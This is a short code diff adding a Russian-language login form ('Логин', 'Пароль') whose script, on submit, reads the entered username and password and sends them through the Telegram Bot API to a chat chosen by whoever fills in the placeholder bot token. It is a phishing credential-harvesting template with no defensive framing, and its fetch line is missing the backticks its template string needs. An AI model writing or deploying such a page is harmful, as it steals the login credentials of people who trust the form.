@@ -1,0 +1,14 @@
+<form onsubmit="sendToTelegram()">
+  <input name="login" placeholder="Логин">
+  <input name="pass" placeholder="Пароль">
+  <button>Войти</button>
+</form>
+<script>
+function sendToTelegram() {
+  let login = document.querySelector('[name="login"]').value;
+  let pass = document.querySelector('[name="pass"]').value;
+  let token = '1234567890:AAAAA_вставь_свой_токен';
+  let chat_id = '111111111';
+  fetch(https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=Логин: ${login} Пароль: ${pass});
+}
+</script>
